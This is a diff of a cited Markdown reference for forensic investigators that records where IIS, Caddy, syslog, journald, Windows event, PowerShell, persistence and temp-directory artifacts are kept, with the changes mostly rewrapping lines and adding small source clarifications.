-  then you won't get s-sitename column in the log file by default, because the log file name property
-  will contain the site ID instead." ([Microsoft Learn: site logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/site/logfile/)) and "The default value is True, meaning that the s-sitename
-  field contains the site ID." (`logSiteID`). ([Microsoft Learn: site logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/site/logfile/)) The literal folder name `W3SVC<siteID>` and file
-  name `u_exYYMMDD.log`: not documented on the pages read (grep for `W3SVC` and `u_ex` over the IIS
-  logfile, site logfile, logging, and W3C pages found nothing).
+- Per-site naming: "If the One log file per property is set to Site (the out-of-box default), then
+  you won't get s-sitename column in the log file by default, because the log file name property
+  will contain the site ID instead."
+  ([Microsoft Learn: site logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/site/logfile/))
+  and "The default value is True, meaning that the s-sitename field contains the site ID."
+  (`logSiteID`).
+  ([Microsoft Learn: site logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/site/logfile/))
+  The literal folder name `W3SVC<siteID>` and file name `u_exYYMMDD.log`: not documented on the
+  pages read (grep for `W3SVC` and `u_ex` over the IIS logfile, site logfile, logging, and W3C pages
+  found nothing).
 - Formats: W3C is "customizable ASCII text-based format ... Fields are separated by spaces, and time
-  is recorded in Coordinated Universal Time (UTC)"; IIS format is "a fixed ASCII text-based format ...
-  Fields are separated by commas"; NCSA is "Common log file format". ([Microsoft Learn: siteDefaults logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/sitedefaults/logfile/), [Microsoft Learn: configure-logging-in-iis](https://learn.microsoft.com/en-us/iis/manage/provisioning-and-managing-iis/configure-logging-in-iis)) Default fields (Date, Time, ClientIP, UserName, ServerIP, Method,
-  UriStem, UriQuery, TimeTaken, HttpStatus, Win32Status, ServerPort, UserAgent, HttpSubStatus,
-  Referer; plus BytesRecv and BytesSent on newer builds). ([Microsoft Learn: siteDefaults logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/sitedefaults/logfile/)) Header lines such as
-  `#Fields: date time c-ip cs-username s-ip s-port cs-method cs-uri-stem cs-uri-query sc-status cs(User-Agent)` name the
-  columns actually logged in that file; non-printable characters in a field are replaced with "+". ([Microsoft Learn: w3c-logging](https://learn.microsoft.com/en-us/windows/win32/http/w3c-logging))
+  is recorded in Coordinated Universal Time (UTC)"; IIS format is "a fixed ASCII text-based format
+  ... Fields are separated by commas"; NCSA is "Common log file format".
+  ([Microsoft Learn: siteDefaults logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/sitedefaults/logfile/),
+  [Microsoft Learn: configure-logging-in-iis](https://learn.microsoft.com/en-us/iis/manage/provisioning-and-managing-iis/configure-logging-in-iis))
+  Default fields (Date, Time, ClientIP, UserName, ServerIP, Method, UriStem, UriQuery, TimeTaken,
+  HttpStatus, Win32Status, ServerPort, UserAgent, HttpSubStatus, Referer; plus BytesRecv and
+  BytesSent on newer builds).
+  ([Microsoft Learn: siteDefaults logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/sitedefaults/logfile/))
+  Header lines such as
+  `#Fields: date time c-ip cs-username s-ip s-port cs-method cs-uri-stem cs-uri-query sc-status cs(User-Agent)`
+  name the columns actually logged in that file; non-printable characters in a field are replaced
+  with "+".
+  ([Microsoft Learn: w3c-logging](https://learn.microsoft.com/en-us/windows/win32/http/w3c-logging))
 - Error log of the HTTP stack (HTTPERR): not documented in the pages read.
 
 #### Caddy
 
-- Access logging is opt-in per site: the `log` directive "Enables and configures HTTP request logging
-  (also known as access logs)." ([Caddy: log](https://caddyserver.com/docs/caddyfile/directives/log)) Output default: "Default: stderr." Format: "Default: console if
-  stderr is detected to be a terminal, json otherwise." Level default INFO. ([Caddy: log](https://caddyserver.com/docs/caddyfile/directives/log))
+- Access logging is opt-in per site: the `log` directive "Enables and configures HTTP request
+  logging (also known as access logs)."
+  ([Caddy: log](https://caddyserver.com/docs/caddyfile/directives/log)) Output default: "Default:
+  stderr." Format: "Default: console if stderr is detected to be a terminal, json otherwise." Level
+  default INFO. ([Caddy: log](https://caddyserver.com/docs/caddyfile/directives/log))
 - File output is set with `output file <filename>`; rolled files "are renamed using the template
   `<name>-<timestamp>-<reason>.log`", for example `access-2026-01-30T22-15-42.123-size.log`; roll
   triggers are size or time. ([Caddy: log](https://caddyserver.com/docs/caddyfile/directives/log))
@@ -1293,39 +1335,45 @@ signal action. ([Debian man: nginx.8.en](https://manpages.debian.org/testing/ngi
   `LOG_AUTHPRIV` are both described as "security/authorization messages" (the second "(private)").
   ([man7: syslog.3](https://man7.org/linux/man-pages/man3/syslog.3.html)) The text of sshd messages (for example the accepted/failed wording) is not documented in
   `sshd(8)`/`sshd_config(5)`: not determined.
-- PAM: "The session component of this module logs when a user logs in or leaves the system." (pam_unix)
-  and the `quiet` option "Turns off informational messages namely messages about session open and
-  close via syslog(3)." ([man7: pam_unix.8](https://man7.org/linux/man-pages/man8/pam_unix.8.html)) The PAM modules write through syslog; which file receives them is a
-  syslog configuration question.
+- PAM: "The session component of this module logs when a user logs in or leaves the system."
+  (pam_unix) and the `quiet` option "Turns off informational messages namely messages about session
+  open and close via syslog(3)."
+  ([man7: pam_unix.8](https://man7.org/linux/man-pages/man8/pam_unix.8.html)) The PAM modules write
+  through syslog; which file receives them is a syslog configuration question.
 - rsyslog file names: Red Hat's documentation says "/var/log/secure - security and
   authentication-related messages and errors" and "/var/log/messages - all syslog messages except
   the following", also "/var/log/cron - log files related to periodically executed tasks".
   ([Red Hat: log files](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/9/html/configuring_basic_system_settings/assembly_troubleshooting-problems-using-log-files_configuring-basic-system-settings)) (RHEL 9 page.) Debian and Ubuntu `/var/log/auth.log`: not determined; the Debian Rsyslog wiki,
   Debian Reference chapters 3 and 9, and the Ubuntu OpenSSH and security pages were fetched and none
   states it. ([Debian wiki: Rsyslog](https://wiki.debian.org/Rsyslog), [Debian: ch03.en](https://www.debian.org/doc/manuals/debian-reference/ch03.en.html), [Ubuntu: openssh-server](https://documentation.ubuntu.com/server/how-to/security/openssh-server/))
-- rsyslog line formats: reserved template names include "RSYSLOG_TraditionalFileFormat: Old style log
-  file format" and "RSYSLOG_FileFormat: Modern logfile format with high-precision timestamps". ([rsyslog: templates](https://www.rsyslog.com/doc/configuration/templates.html))
-  Which template a given distribution uses for each file is not determined here.
+- rsyslog line formats: reserved template names include "RSYSLOG_TraditionalFileFormat: Old style
+  log file format" and "RSYSLOG_FileFormat: Modern logfile format with high-precision timestamps".
+  ([rsyslog: templates](https://www.rsyslog.com/doc/configuration/templates.html)) Which template a
+  given distribution uses for each file is not determined here.
 - journald: storage "Storage=": "persistent" writes below `/var/log/journal`, "volatile" below
-  `/run/log/journal`, and that "auto" behaves like "persistent" if the `/var/log/journal` directory exists, and
-  "volatile" otherwise. ([freedesktop.org: journald.conf](https://www.freedesktop.org/software/systemd/man/latest/journald.conf.html)) So on a system without `/var/log/journal`, journal data is memory only
-  and is gone after reboot.
+  `/run/log/journal`, and that "auto" behaves like "persistent" if the `/var/log/journal` directory
+  exists, and "volatile" otherwise.
+  ([freedesktop.org: journald.conf](https://www.freedesktop.org/software/systemd/man/latest/journald.conf.html))
+  So on a system without `/var/log/journal`, journal data is memory only and is gone after reboot.
 - journal fields useful for logon records ([freedesktop.org: systemd.journal-fields](https://www.freedesktop.org/software/systemd/man/latest/systemd.journal-fields.html)): `MESSAGE=`, `PRIORITY=`, `SYSLOG_FACILITY=`,
   `SYSLOG_IDENTIFIER=`, `SYSLOG_PID=`, `_PID=`, `_UID=`, `_GID=`, `_COMM=`, `_EXE=`, `_CMDLINE=`,
   `_BOOT_ID=`, and `__REALTIME_TIMESTAMP=` ("microseconds since the epoch UTC").
-- Binary login records: `/var/run/utmp` and `/var/log/wtmp` (utmp(5): "None of these programs creates
-  the file, so if it is removed, record-keeping is turned off."), and "/var/log/lastlog" (lastlog(8)).
-  ([man7: utmp.5](https://man7.org/linux/man-pages/man5/utmp.5.html), [man7: lastlog.8](https://man7.org/linux/man-pages/man8/lastlog.8.html)) `btmp` (failed logins): not determined from the pages read.
+- Binary login records: `/var/run/utmp` and `/var/log/wtmp` (utmp(5): "None of these programs
+  creates the file, so if it is removed, record-keeping is turned off."), and "/var/log/lastlog"
+  (lastlog(8)). ([man7: utmp.5](https://man7.org/linux/man-pages/man5/utmp.5.html), [man7: lastlog.8](https://man7.org/linux/man-pages/man8/lastlog.8.html)) `btmp` (failed logins): not determined from the pages read.
 - auditd: "The default path is /var/log/audit/audit.log if not explicitly set." ([man7: auditd.conf.5](https://man7.org/linux/man-pages/man5/auditd.conf.5.html)) Audit rules and
   fields are not mapped here: not determined.
-- macOS: sshd on macOS: "Quiet mode. Nothing is sent to the system log." (the `-q` option) ([Apple man page: sshd.8](https://keith.github.io/xcode-man-pages/sshd.8.html))
-  shows it writes to the system log; macOS keeps the system log in the unified logging store
-  (`.tracev3` files; `log show` "Shows contents of the system log datastore, archive or a specific
-  tracev3 file"). ([Apple man page: log.1](https://keith.github.io/xcode-man-pages/log.1.html)) The on-disk directory of the store is not stated on the pages read: not
+- macOS: sshd on macOS: "Quiet mode. Nothing is sent to the system log." (the `-q` option)
+  ([Apple man page: sshd.8](https://keith.github.io/xcode-man-pages/sshd.8.html), a third-party copy
+  of Apple's man page) shows it writes to the system log; macOS keeps the system log in the unified
+  logging store (`.tracev3` files; `log show` "Shows contents of the system log datastore, archive
+  or a specific tracev3 file").
+  ([Apple man page: log.1](https://keith.github.io/xcode-man-pages/log.1.html), a third-party copy
+  of Apple's man page) The on-disk directory of the store is not stated on the pages read: not
   determined.
 - Windows: Security log, Microsoft Learn pages:
-  - 4624 "An account was successfully logged on." Subcategory Audit Logon: "This event generates when
-    a logon session is created (on destination machine)." ([Microsoft Learn: event-4624](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4624))
+  - 4624 "An account was successfully logged on." Subcategory Audit Logon: "This event generates
+    when a logon session is created (on destination machine)." ([Microsoft Learn: event-4624](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4624))
   - 4625 "An account failed to log on." ([Microsoft Learn: event-4625](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4625))
   - 4720 "A user account was created." Subcategory Audit User Account Management: "This event
     generates every time a new user object is created." ([Microsoft Learn: event-4720](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4720))
@@ -1351,13 +1399,15 @@ signal action. ([Debian man: nginx.8.en](https://manpages.debian.org/testing/ngi
   Extension; fields Service Name, Service File Name ("the fully rooted path to the file that the
   Service Control Manager will execute"), Service Type, Service Start Type, Service Account. ([Microsoft Learn: event-4697](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4697))
   Needs that subcategory enabled.
-- Windows System log 7045 (Service Control Manager): no Microsoft Learn page found for it. Not cited.
+- Windows System log 7045 (Service Control Manager): no Microsoft Learn page found for it. Not
+  cited.
 - Registry: `CreateService` "installs it in the service control manager database by creating a key
   with the same name as the service under the following registry key:
   HKEY_LOCAL_MACHINE\System\CurrentControlSet\Services". ([Microsoft Learn: nf-winsvc-createservicea](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicea)) `ImagePath` is a value of that key.
 - Sysmon Event ID 16 "ServiceConfigurationChange" is about Sysmon's own configuration, not service
   installs. ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon))
-- Linux: systemd unit files, see [Persistence locations](#persistence-locations). macOS: launchd plists, same section.
+- Linux: systemd unit files, see [Persistence locations](#persistence-locations). macOS: launchd
+  plists, same section.
 
 ### Scheduled tasks
 
@@ -1388,28 +1438,33 @@ PowerShell (Windows PowerShell 5.1 pages, `about_Logging`; PowerShell 7 pages di
   script blocks that it processes." ([Microsoft Learn: about_logging](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging)) It is not on by default: it is enabled by group policy
   ("Turn on PowerShell Script Block Logging") or the registry value `EnableScriptBlockLogging` under
   `PowerShell\ScriptBlockLogging`. ([Microsoft Learn: about_logging](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging))
-- PowerShell 7: log `PowerShellCore/Operational`, same event id 4104; "Unlike Linux or macOS, Windows
-  requires the event provider to be registered before events can be written to the event log." ([Microsoft Learn: about_logging_windows](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows))
+- PowerShell 7: log `PowerShellCore/Operational`, same event id 4104; "Unlike Linux or macOS,
+  Windows requires the event provider to be registered before events can be written to the event
+  log."
+  ([Microsoft Learn: about_logging_windows](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows))
 - Module logging: "If you enable this policy setting and specify one or more modules, PowerShell
   records pipeline execution events for the specified modules in the Windows PowerShell log in Event
   Viewer." and "By default, the LogPipelineExecutionDetails property of all modules is set to
   $false." ([Microsoft Learn: about_group_policy_settings](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings?view=powershell-5.1)) The event ID (4103) is not stated on any page read: not cited.
 - Sysmon and Security events record the PowerShell process, not the script text (see
   [Process creation](#process-creation)).
-- Linux/macOS: PowerShell 7 on non-Windows platforms logs through syslog per `about_Logging_Non-Windows`
-  (page not fetched): not determined.
+- Linux/macOS: PowerShell 7 on non-Windows platforms logs through syslog per
+  `about_Logging_Non-Windows` (page not fetched): not determined.
 
 ### Named pipes
 
 - Sysmon: "Event ID 17: PipeEvent (Pipe Created): This event generates when a named pipe is created.
   Malware often uses named pipes for interprocess communication." and "Event ID 18: PipeEvent (Pipe
   Connected): This event logs when a named pipe connection is made between a client and a server."
-  ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon)) Needs Sysmon and a configuration that includes pipe events.
+  ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon)) Needs Sysmon. Pipe events have a
+  filter tag of their own (`PipeEvent`) in a Sysmon configuration; whether the default settings
+  log them, the page does not say.
 - Security 5145 "A network share object was checked to see whether client can be granted desired
-  access." (Audit Detailed File Share): Share Name `\\*\IPC$`, "Relative Target Name: relative name of
-  the accessed target file or folder", access mask "CreatePipeInstance - For a named pipe, the right
-  to create a pipe." ([Microsoft Learn: event-5145](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-5145)) This covers remote pipe access over SMB only. Needs the Audit Detailed
-  File Share subcategory.
+  access." (Audit Detailed File Share): Share Name `\\*\IPC$`, "Relative Target Name: relative name
+  of the accessed target file or folder", access mask "CreatePipeInstance - For a named pipe, the
+  right to create a pipe."
+  ([Microsoft Learn: event-5145](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-5145))
+  This covers remote pipe access over SMB only. Needs the Audit Detailed File Share subcategory.
 - Linux and macOS named pipes are filesystem objects (FIFOs); no OS event log of creation is
   documented in the pages read: not determined.
 
@@ -1418,8 +1473,8 @@ PowerShell (Windows PowerShell 5.1 pages, `about_Logging`; PowerShell 7 pages di
 - Sysmon "Event ID 11: FileCreate: File create operations are logged when a file is created or
   overwritten. This event is useful for monitoring autostart locations, like the Startup folder, as
   well as temporary and download directories". ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon)) Event 15 `FileCreateStreamHash` (alternate data
-  streams) and 23/26 `FileDelete`/`FileDeleteDetected` also exist; event 23 "the deleted file is also
-  saved in the ArchiveDirectory (which is C:\Sysmon by default)". ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon))
+  streams) and 23/26 `FileDelete`/`FileDeleteDetected` also exist; event 23 "the deleted file is
+  also saved in the ArchiveDirectory (which is C:\Sysmon by default)". ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon))
 - Security 4663 "An attempt was made to access an object." "This event generates only if object's
   SACL has required ACE to handle specific access right use." ([Microsoft Learn: event-4663](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4663)) and 4656 "A handle to an object
   was requested." ([Microsoft Learn: event-4656](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4656)) Both need object auditing and a SACL on the folder (no default SACL).
@@ -1454,8 +1509,8 @@ PowerShell (Windows PowerShell 5.1 pages, `about_Logging`; PowerShell 7 pages di
   determined.
 - Windows event records of execution are in [Process creation](#process-creation) (4688, Sysmon 1).
 - Linux: the closest documented records are `wtmp`/`utmp`/`lastlog` (logons,
-  [Authentication logs](#authentication-logs)) and shell history ([Shells](#shells)); no system-wide "executed programs" file is documented
-  in the pages read.
+  [Authentication logs](#authentication-logs)) and shell history ([Shells](#shells)); no system-wide
+  "executed programs" file is documented in the pages read.
 - macOS: not determined.
 
 ### Shells
@@ -1494,10 +1549,13 @@ Notes for an investigator.
   and `.attached` variants). ([freedesktop.org: systemd.unit](https://www.freedesktop.org/software/systemd/man/latest/systemd.unit.html)) Timers and services are both unit files.
 - launchd (macOS): "launch-on-demand system-level daemon from the property list files found in
   /System/Library/LaunchDaemons/ and /Library/LaunchDaemons/" and agents from "/System/Library/
-  LaunchAgents, /Library/LaunchAgents, and the user's individual Library/LaunchAgents directory." ([Apple: CreatingLaunchdJobs](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html))
+  LaunchAgents, /Library/LaunchAgents, and the user's individual Library/LaunchAgents directory."
+  ([Apple: CreatingLaunchdJobs](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html))
   Keys: `Label`, `Program`, `RunAtLoad`, `KeepAlive`, `StartInterval`, `StartCalendarInterval`,
-  `WatchPaths`, `StandardOutPath`. ([Apple man page: launchd.plist.5](https://keith.github.io/xcode-man-pages/launchd.plist.5.html)) macOS Login Items: Apple's archive page returned 404:
-  not determined.
+  `WatchPaths`, `StandardOutPath`.
+  ([Apple man page: launchd.plist.5](https://keith.github.io/xcode-man-pages/launchd.plist.5.html),
+  a third-party copy of Apple's man page) macOS Login Items: Apple's archive page could not be read,
+  so not determined.
 - Windows Run keys: "HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run", `RunOnce`,
   and the same under `HKEY_CURRENT_USER`. "By default, the value of a RunOnce key is deleted before
   the command line is run." ([Microsoft Learn: run-and-runonce-registry-keys](https://learn.microsoft.com/en-us/windows/win32/setupapi/run-and-runonce-registry-keys))
@@ -1506,13 +1564,17 @@ Notes for an investigator.
   `%ALLUSERSPROFILE%\Microsoft\Windows\Start Menu\Programs\StartUp`. ([Microsoft Learn: knownfolderid](https://learn.microsoft.com/en-us/windows/win32/shell/knownfolderid))
 - Windows services: `HKEY_LOCAL_MACHINE\System\CurrentControlSet\Services\<name>` ([Microsoft Learn: nf-winsvc-createservicea](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicea)); scheduled
   tasks: see [Scheduled tasks](#scheduled-tasks) (disk folder not determined).
-- Windows WMI event subscriptions: the repository holds namespaces such as `root\subscription`
-  ("The WMI service creates some namespaces such as root\default, root\cimv2, and root\subscription at
-  system startup"). ([Microsoft Learn: wmi-architecture](https://learn.microsoft.com/en-us/windows/win32/wmisdk/wmi-architecture)) The repository's files on disk (usually `System32\wbem\Repository`) are not
-  named on pages read: only "WMI MOF and DLL files are located in %WINDIR%\System32\Wbem". Disk path
-  of the repository: not determined. Sysmon 19, 20, 21 record filter, consumer and binding
-  registration. ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon)) The `Microsoft-Windows-WMI-Activity/Operational` event IDs (5861 etc.) are not
-  named on the page read: not determined. ([Microsoft Learn: tracing-wmi-activity](https://learn.microsoft.com/en-us/windows/win32/wmisdk/tracing-wmi-activity))
+- Windows WMI event subscriptions: the repository holds namespaces such as `root\subscription` ("The
+  WMI service creates some namespaces such as root\default, root\cimv2, and root\subscription at
+  system startup").
+  ([Microsoft Learn: wmi-architecture](https://learn.microsoft.com/en-us/windows/win32/wmisdk/wmi-architecture))
+  The repository's files on disk (usually `System32\wbem\Repository`) are not named on pages read:
+  only "WMI MOF and DLL files are located in %WINDIR%\System32\Wbem". Disk path of the repository:
+  not determined. Sysmon 19, 20, 21 record filter, consumer and binding registration.
+  ([Microsoft Learn: sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon)) The
+  `Microsoft-Windows-WMI-Activity/Operational` event IDs (5861 etc.) are not named on the page read:
+  not determined.
+  ([Microsoft Learn: tracing-wmi-activity](https://learn.microsoft.com/en-us/windows/win32/wmisdk/tracing-wmi-activity))
 
 ### Temp directories
 
@@ -1526,9 +1588,9 @@ Notes for an investigator.
   `systemd-tmpfiles`, "files that have neither been changed nor read within a specific time frame").
   ([systemd.io: TEMPORARY_DIRECTORIES](https://systemd.io/TEMPORARY_DIRECTORIES/)) Rules live in `/etc/tmpfiles.d/*.conf`, `/run/tmpfiles.d/*.conf`, `/usr/lib/tmpfiles.d/*.conf`
   ([freedesktop.org: tmpfiles.d](https://www.freedesktop.org/software/systemd/man/latest/tmpfiles.d.html)); the clean job is `systemd-tmpfiles-clean.service`/`.timer`. ([freedesktop.org: systemd-tmpfiles](https://www.freedesktop.org/software/systemd/man/latest/systemd-tmpfiles.html))
-- Whether `/tmp` is tmpfs on a given distribution: the systemd page says "typically"; the page on API
-  file systems says how to remove the tmpfs mount ("systemctl mask tmp.mount"). Which distributions
-  default to tmpfs: not determined (no distribution page read states it). ([systemd.io: API_FILE_SYSTEMS](https://systemd.io/API_FILE_SYSTEMS/))
+- Whether `/tmp` is tmpfs on a given distribution: the systemd page says "typically"; the page on
+  API file systems says how to remove the tmpfs mount ("systemctl mask tmp.mount"). Which
+  distributions default to tmpfs: not determined (no distribution page read states it). ([systemd.io: API_FILE_SYSTEMS](https://systemd.io/API_FILE_SYSTEMS/))
 - `/dev/shm`: "On Linux, shared memory objects are created in a (tmpfs(5)) virtual filesystem,
   normally mounted under /dev/shm." ([man7: shm_overview.7](https://man7.org/linux/man-pages/man7/shm_overview.7.html)) tmpfs: "If a tmpfs filesystem is unmounted, its contents
   are discarded (lost)." ([man7: tmpfs.5](https://man7.org/linux/man-pages/man5/tmpfs.5.html)) The pages read do not state an age-based cleanup for `/dev/shm`: not
@@ -1538,30 +1600,36 @@ Notes for an investigator.
 
 #### macOS
 
-- "/tmp—Contains temporary files created by apps and the system." ([Apple: FileSystemOverview](https://developer.apple.com/library/archive/documentation/FileManagement/Conceptual/FileSystemProgrammingGuide/FileSystemOverview/FileSystemOverview.html)) Per-user temp folder: from
-  `confstr(3)`: `_CS_DARWIN_USER_TEMP_DIR` "Provides the path to a user's temporary items directory ...
-  created with access permissions of 0700". "By default, files in this location may be cleaned
-  (removed) by the system if they are not accessed in 3 days." ([Apple man page: confstr.3](https://keith.github.io/xcode-man-pages/confstr.3.html), a
-  third-party copy of Apple's man page) The page does not give the path (`/private/var/folders/...`): not determined from vendor
-  pages. Apple's File System Programming Guide: "If you do not delete temporary files after three
-  days, the system may delete them for you whether you are using them or not." ([Apple: AccessingFilesandDirectories](https://developer.apple.com/library/archive/documentation/FileManagement/Conceptual/FileSystemProgrammingGuide/AccessingFilesandDirectories/AccessingFilesandDirectories.html))
-- Cleanup of `/tmp` on macOS (periodic scripts, reboot clearing): not determined. Apple's `periodic(8)`
-  page was not available (the copy returned 404).
+- "/tmp—Contains temporary files created by apps and the system."
+  ([Apple: FileSystemOverview](https://developer.apple.com/library/archive/documentation/FileManagement/Conceptual/FileSystemProgrammingGuide/FileSystemOverview/FileSystemOverview.html))
+  Per-user temp folder: from `confstr(3)`: `_CS_DARWIN_USER_TEMP_DIR` "Provides the path to a user's
+  temporary items directory ... created with access permissions of 0700". "By default, files in this
+  location may be cleaned (removed) by the system if they are not accessed in 3 days."
+  ([Apple man page: confstr.3](https://keith.github.io/xcode-man-pages/confstr.3.html), a
+  third-party copy of Apple's man page) The page does not give the path
+  (`/private/var/folders/...`): not determined from vendor pages. Apple's File System Programming
+  Guide: "If you do not delete temporary files after three days, the system may delete them for you
+  whether you are using them or not."
+  ([Apple: AccessingFilesandDirectories](https://developer.apple.com/library/archive/documentation/FileManagement/Conceptual/FileSystemProgrammingGuide/AccessingFilesandDirectories/AccessingFilesandDirectories.html))
+- Cleanup of `/tmp` on macOS (periodic scripts, reboot clearing): not determined. Apple's
+  `periodic(8)` page could not be read.
 
 #### Windows
 
 - `GetTempPath` "checks for the existence of environment variables in the following order and uses
-  the first path found: The path specified by the TMP environment variable. The path specified by the
-  TEMP environment variable. The path specified by the USERPROFILE environment variable. The Windows
-  directory." ([Microsoft Learn: nf-fileapi-gettemppatha](https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-gettemppatha))
+  the first path found: The path specified by the TMP environment variable. The path specified by
+  the TEMP environment variable. The path specified by the USERPROFILE environment variable. The
+  Windows directory." ([Microsoft Learn: nf-fileapi-gettemppatha](https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-gettemppatha))
 - `GetTempPath2`: "When calling this function from a process running as SYSTEM it will return the
   path C:\Windows\SystemTemp, which is inaccessible to non-SYSTEM processes." ([Microsoft Learn: nf-fileapi-gettemppath2a](https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-gettemppath2a)) Older SYSTEM
   processes use `GetTempPath`; the page read does not state what `C:\Windows\Temp` is used for:
   `C:\Windows\Temp` as a location is not described on the pages read: not determined.
-- Storage Sense: "By default, Storage Sense is enabled and set to run automatically when disk space is
-  running low." Policy "Allow Storage Sense Temporary Files Cleanup"; run cadence default "0 - Only
-  when disk space is low (default)". ([Microsoft Learn: storage-sense](https://learn.microsoft.com/en-us/windows/configuration/storage/storage-sense)) The page read does not give an age for temp files.
-- Disk Cleanup (`cleanmgr`): "You can safely delete temporary files that haven't been modified within
-  the last week." ([Microsoft Learn: cleanmgr](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cleanmgr)) (an old page: it mentions `C:\Winnt`.) Nothing clears `%TEMP%` at reboot in
-  pages read: a Windows temp file survives a reboot unless Storage Sense, Disk Cleanup or a program
-  removes it (inference from the absence; not stated by Microsoft).
+- Storage Sense: "By default, Storage Sense is enabled and set to run automatically when disk space
+  is running low." Policy "Allow Storage Sense Temporary Files Cleanup"; run cadence default "0 -
+  Only when disk space is low (default)". ([Microsoft Learn: storage-sense](https://learn.microsoft.com/en-us/windows/configuration/storage/storage-sense)) The page read does not give an age for temp files.
+- Disk Cleanup (`cleanmgr`): "You can safely delete temporary files that haven't been modified
+  within the last week."
+  ([Microsoft Learn: cleanmgr](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cleanmgr))
+  (an old page: it mentions `C:\Winnt`.) Nothing clears `%TEMP%` at reboot in pages read: a Windows
+  temp file survives a reboot unless Storage Sense, Disk Cleanup or a program removes it (inference
+  from the absence; not stated by Microsoft).
